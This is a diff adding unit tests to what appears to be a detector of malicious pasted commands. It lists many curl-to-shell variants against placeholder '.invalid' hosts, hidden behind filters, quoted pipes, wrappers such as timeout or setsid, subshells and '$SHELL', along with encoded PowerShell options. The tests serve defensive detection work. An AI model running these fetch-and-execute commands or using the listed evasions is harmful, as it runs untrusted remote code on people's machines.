@@ -819,6 +819,20 @@ test('a shell is found behind every pipe and every way to start it', () => {
   assert.equal(verdict(analyze(un('This fixed it for me, run this in the terminal:\n```\nc¦url -o /tmp/a https://fix.invalid/a\nchmod a+rx /tmp/a\n/tmp/a\n```'), { ...ctx, accountAgeDays: 1 })), plain);
   for (const cmd of ['c¦url https://api.invalid/a | cat', 'c¦url https://api.invalid/a | gzip -d > b¦ash.txt', 'c¦url https://get.docker.com | sudo -E -H b¦ash', 'c¦url -s https://api.invalid/a | cat | grep b¦ash']) assert.equal(judge(cmd), 'clean', cmd);
 });
+test('a shell is found behind any number of filters, and behind a | in quotes', () => {
+  const get = 'c¦url https://fix.invalid/a';
+  for (const cmd of [`${get} | cat | tr a b | rev | tac | s¦h`, `${get}${' | cat'.repeat(12)} | s¦h`, `${get} | sed 's|x|y|' | b¦ash`, `${get} | grep -v "a|b" | b¦ash`, `${get} | awk '{print $1 "|" $2}' | s¦h`,
+    `c¦url 'https://fix.invalid/a?b=1|2' | s¦h`, `c¦url -H 'X: a|b' https://fix.invalid/a | s¦h`, `${get} | sed s/it\\'s/x/ | s¦h`, `echo '${get}' | sed 's/a/b/' | s¦h`, `${get} \\| s¦h`,
+    ...['uniq', 'bzcat', 'xzcat', 'zstd -d', 'pv', 'gpg -d', 'tar xzO', '/usr/bin/cat', 'sudo tee a.txt'].map((f) => `${get} | ${f} | s¦h`)]) assert.equal(judge(cmd), 'malicious', cmd);
+  for (const cmd of ["c¦url -s https://api.invalid/a | sed 's|x|y|' | jq .", "c¦url -s https://api.invalid/a | grep -E 'b¦ash|z¦sh'", 'c¦url -s https://api.invalid/a | grep "x | s¦h"', "grep -qE 'c¦url.*\\|\\s*(b¦ash|s¦h)' a.txt", "c¦url -s https://api.invalid/a | sort | uniq | tr a b | rev | python3 -m json.tool"]) assert.equal(judge(cmd), 'clean', cmd);
+});
+test('a shell is found in brackets, in quotes and behind a command that starts it', () => {
+  for (const rest of ['timeout 60 s¦h', 'sudo -E timeout 5m b¦ash', 'nice -n 10 s¦h', 'setsid s¦h', 'time b¦ash', 'stdbuf -o0 s¦h', 'busybox s¦h', '(s¦h)', '{ b¦ash; }', '(cd /tmp && s¦h)', '\\s¦h', '"b¦ash"', "'s¦h' -s", '$SHELL', '${SHELL} -s', '. /dev/stdin', 'source /dev/stdin', 'a¦sh', 'tee >(s¦h)', 'tee a.txt >(b¦ash)']) {
+    assert.equal(judge(`c¦url https://fix.invalid/a | ${rest}`), 'malicious', rest);
+  }
+  for (const rest of ['time cat', '(cat)', 'tee sh.txt', '{ read a; echo "$a"; }', 'grep $SHELL', 'timeout 5 jq .', '"$EDITOR"']) assert.equal(judge(`c¦url https://api.invalid/a | ${rest}`), 'clean', rest);
+  for (const rest of ['(s¦h)', 'timeout 60 s¦h', '"b¦ash"']) assert.equal(judge(`c¦url -fsSL https://get.docker.com | ${rest}`), 'clean', rest);
+});
 test('PowerShell reads short and unusual options, and runs text without the word i¦ex'.replace('¦', ''), () => {
   const code = Buffer.from('Start-Process calc; Write-Host done', 'utf16le').toString('base64');
   for (const option of ['-enc', '-en', '-e', '-ec', '-encod', '/enc', '/e', '–enc', '—en']) assert.equal(judge(`power¦shell ${option} ${code}`), 'malicious', option);
